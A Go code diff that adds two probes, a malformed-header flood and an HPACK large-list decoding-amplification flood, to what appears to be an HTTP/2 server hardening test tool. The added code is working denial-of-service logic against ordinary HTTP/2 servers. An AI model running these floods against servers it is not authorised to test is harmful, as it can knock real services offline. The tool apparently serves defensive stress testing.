@@ -18,6 +18,7 @@ import (
 	"time"
 
 	"golang.org/x/net/http2"
+	"golang.org/x/net/http2/hpack"
 )
 
 const (
@@ -27,6 +28,9 @@ const (
 	bombBytes = 140_000
 	bombName  = "x-bomb"
 	bombValue = 4_096 - 32 - len(bombName)
+	// largeListFields is how many fields of 33 bytes a large valid list adds.
+	// It stays under the default limit of 64 KiB with about 2 KB on the wire.
+	largeListFields = 1_800
 
 	stallTick  = 5 * time.Second
 	stallQuiet = 250 * time.Millisecond
@@ -71,11 +75,13 @@ type attack struct {
 
 var hardeningProbes = map[string]func(*attack) (map[string]any, error){
 	"rapid-reset":         flood(rapidReset),
+	"malformed-flood":     flood(malformedFlood),
 	"ping-flood":          flood(pingFlood),
 	"settings-flood":      flood(settingsFlood),
 	"priority-flood":      flood(priorityFlood),
 	"window-update-flood": flood(windowUpdateFlood),
 	"empty-data-flood":    flood(emptyDataFlood),
+	"large-list-flood":    flood(largeListFlood),
 	"hpack-bomb":          bombs(repeatBomb(bombBytes), true),
 	"hpack-bomb-frame":    bombs(repeatBomb(maxFrameSize), false),
 	"hpack-integer":       bombs(integerBomb(bombBytes), true),
@@ -244,6 +250,52 @@ func rapidReset(a *attack, facts map[string]any) floodStep {
 		}
 		return c.framer.WriteRSTStream(id, http2.ErrCodeCancel)
 	})
+}
+
+// headerFlood sends complete requests with the blocks in turn.
+func headerFlood(facts map[string]any, blocks ...[]byte) floodStep {
+	streams := uint64(0)
+	facts["streams"] = &streams
+	return func(c *rawH2) error {
+		for range floodBatch {
+			id := c.nextID
+			c.nextID += 2
+			block := blocks[streams%uint64(len(blocks))]
+			streams++
+			if err := c.headerFrames(id, block, true); err != nil {
+				return err
+			}
+		}
+		return nil
+	}
+}
+
+func malformedFlood(_ *attack, facts map[string]any) floodStep {
+	return headerFlood(facts, malformedBlock())
+}
+
+// malformedBlock is a request with a field that RFC 9113 §8.2.2 forbids.
+func malformedBlock() []byte {
+	var block bytes.Buffer
+	encoder := hpack.NewEncoder(&block)
+	for _, field := range [][2]string{{":method", "POST"}, {":scheme", "https"}, {":path", "/"}, {"te", "gzip"}} {
+		_ = encoder.WriteField(hpack.HeaderField{Name: field[0], Value: field[1], Sensitive: true})
+	}
+	return block.Bytes()
+}
+
+// largeListFlood takes turns between a list just under the limit and one over
+// it, which cost a server far more to decode than their bytes suggest.
+func largeListFlood(a *attack, facts map[string]any) floodStep {
+	address := a.run.attacked().address
+	return headerFlood(facts, largeListBlock(address), repeatBomb(maxFrameSize)(address, kindUnary))
+}
+
+// largeListBlock is a valid request that adds one short entry to the dynamic
+// table and refers to it with one byte for each further field.
+func largeListBlock(address string) []byte {
+	block := append(requestBlock(address, kindUnary, 0), 0x40, 1, 'a', 0)
+	return append(block, bytes.Repeat([]byte{0x80 | 62}, largeListFields)...)
 }
 
 func pingFlood(*attack, map[string]any) floodStep {
